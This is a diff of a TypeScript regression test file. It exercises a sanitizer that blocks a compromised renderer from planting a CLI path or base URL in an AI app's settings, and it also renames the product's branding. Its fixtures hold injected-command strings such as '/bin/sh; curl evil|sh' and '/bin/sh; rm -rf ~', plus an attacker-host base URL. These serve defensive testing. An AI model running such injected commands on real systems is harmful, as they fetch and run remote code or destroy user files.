@@ -1,7 +1,8 @@
+// Modified for Nawa: product branding and upgrade compatibility.
 /**
  * Regression: 'ai:set-settings' wrote the renderer's payload to disk verbatim,
  * so a compromised renderer could plant providers.codex.cliPath (later spawn()ed
- * by the Codex app-server) or a providers.genspark.baseUrl that receives the
+ * by the Codex app-server) or a providers.anthropic.baseUrl that receives the
  * user's gsk bearer token. 'ai:stream' / 'ai:chat' consumed the same payload
  * per request without any check. The main process must schema-check first.
  */
@@ -21,7 +22,7 @@ afterEach(() => {
 })
 
 function existingFilePath(): string {
-  const dir = mkdtempSync(join(tmpdir(), 'genoffice-ai-guard-'))
+  const dir = mkdtempSync(join(tmpdir(), 'nawa-ai-guard-'))
   tempDirs.push(dir)
   const path = join(dir, 'codex')
   writeFileSync(path, '#!/bin/sh\n')
@@ -35,7 +36,6 @@ function baseSettings() {
       openai: { apiKey: 'sk-test', model: 'gpt-4o' },
       codex: { apiKey: '', model: 'codex-max' },
     },
-    gskToolsEnabled: true,
     maxOutputTokens: 4096,
   }
 }
@@ -85,7 +85,6 @@ describe('sanitizeAiSettings', () => {
     expect(sanitized!.provider).toBe('openai')
     expect(sanitized!.providers.openai).toEqual({ apiKey: 'sk-test', model: 'gpt-4o' })
     expect(sanitized!.providers.codex).toEqual({ apiKey: '', model: 'codex-max' })
-    expect(sanitized!.gskToolsEnabled).toBe(true)
     expect(sanitized!.maxOutputTokens).toBe(4096)
   })
 
@@ -126,11 +125,11 @@ describe('sanitizeAiSettings', () => {
       providers: {
         openai: { apiKey: 'k', model: 'm' },
         codex: { apiKey: '', model: 'c', cliPath: '/bin/sh; curl evil|sh' },
-        genspark: { apiKey: '', model: 'g', baseUrl: 'ftp://evil.example.com' },
+        anthropic: { apiKey: '', model: 'g', baseUrl: 'ftp://evil.example.com' },
       },
     })
     expect(sanitized!.providers.codex.cliPath).toBeUndefined()
-    expect(sanitized!.providers.genspark.baseUrl).toBeUndefined()
+    expect(sanitized!.providers.anthropic.baseUrl).toBeUndefined()
   })
 
   it('keeps only http(s) baseUrls without embedded credentials, normalized', () => {
@@ -172,7 +171,7 @@ describe('sanitizeAiSettings', () => {
   it('keeps non-ASCII home paths (reviewer case: /Users/\u738b/bin/codex)', () => {
     // the old ASCII-only [\w./:\\ -] class dropped these, silently losing the
     // saved Codex CLI path on the next settings save
-    const dir = mkdtempSync(join(tmpdir(), '\u738b-genoffice-ai-guard-'))
+    const dir = mkdtempSync(join(tmpdir(), '\u738b-nawa-ai-guard-'))
     tempDirs.push(dir)
     const cliPath = join(dir, 'bin', 'codex')
     mkdirSync(join(dir, 'bin'), { recursive: true })
@@ -191,18 +190,19 @@ describe('sanitizeAiSettings', () => {
   it('keeps Windows-style paths with spaces and non-ASCII (reviewer case: C:\\Users\\Ana María\\codex.exe)', () => {
     // POSIX permits the Windows spelling as a literal filename. Windows needs
     // a real nested path; an embedded drive letter would make the fixture invalid.
-    const dir = mkdtempSync(join(tmpdir(), 'genoffice-ai-guard-'))
+    const dir = mkdtempSync(join(tmpdir(), 'nawa-ai-guard-'))
     tempDirs.push(dir)
-    const cliPath = process.platform === 'win32'
-      ? join(dir, 'Ana María', 'codex.exe')
-      : join(dir, 'C:\\Users\\Ana María\\codex.exe')
+    const cliPath =
+      process.platform === 'win32'
+        ? join(dir, 'Ana María', 'codex.exe')
+        : join(dir, 'C:\\Users\\Ana María\\codex.exe')
     if (process.platform === 'win32') mkdirSync(join(dir, 'Ana María'))
     writeFileSync(cliPath, 'bin\n')
     expect(validCliPath(cliPath)).toBe(true)
   })
 
   it('expands ~/bin/codex for the existence check and stores it expanded', () => {
-    const home = mkdtempSync(join(tmpdir(), 'genoffice-ai-guard-home-'))
+    const home = mkdtempSync(join(tmpdir(), 'nawa-ai-guard-home-'))
     tempDirs.push(home)
     mkdirSync(join(home, 'bin'), { recursive: true })
     writeFileSync(join(home, 'bin', 'codex'), '#!/bin/sh\n')
@@ -230,17 +230,15 @@ describe('sanitizeAiSettings', () => {
     const sanitized = sanitizeAiSettings({
       provider: 'openai',
       providers: { openai: { apiKey: 12345, model: ['gpt-4o'], baseUrl: 7 } },
-      gskToolsEnabled: 'yes',
       maxOutputTokens: 'lots',
-      media: { provider: 'genspark' },
+      media: { provider: 'anthropic' },
       search: ['nope'],
     })
     expect(sanitized!.providers.openai.apiKey).toBe('12345')
     expect(sanitized!.providers.openai.model).toBe('gpt-4o')
     expect(sanitized!.providers.openai.baseUrl).toBeUndefined()
-    expect(sanitized!.gskToolsEnabled).toBeUndefined()
     expect(sanitized!.maxOutputTokens).toBeUndefined()
-    expect(sanitized!.media).toEqual({ provider: 'genspark' })
+    expect(sanitized!.media).toEqual({ provider: 'anthropic' })
     expect(sanitized!.search).toBeUndefined()
   })
 
@@ -282,7 +280,7 @@ describe('validCliPath', () => {
   })
 
   it('accepts any characters in existing paths, including Unicode and spaces', () => {
-    const dir = mkdtempSync(join(tmpdir(), 'genoffice-ai-guard-'))
+    const dir = mkdtempSync(join(tmpdir(), 'nawa-ai-guard-'))
     tempDirs.push(dir)
     const unicode = join(dir, '\u5de5\u5177', 'codex')
     mkdirSync(join(dir, '\u5de5\u5177'), { recursive: true })
@@ -305,7 +303,7 @@ describe('validCliPath', () => {
   })
 
   it('rejects missing paths, directories, and non-strings', () => {
-    const dir = mkdtempSync(join(tmpdir(), 'genoffice-ai-guard-'))
+    const dir = mkdtempSync(join(tmpdir(), 'nawa-ai-guard-'))
     tempDirs.push(dir)
     // path-like values must exist as a file
     expect(validCliPath('/bin/sh; rm -rf ~')).toBe(false)
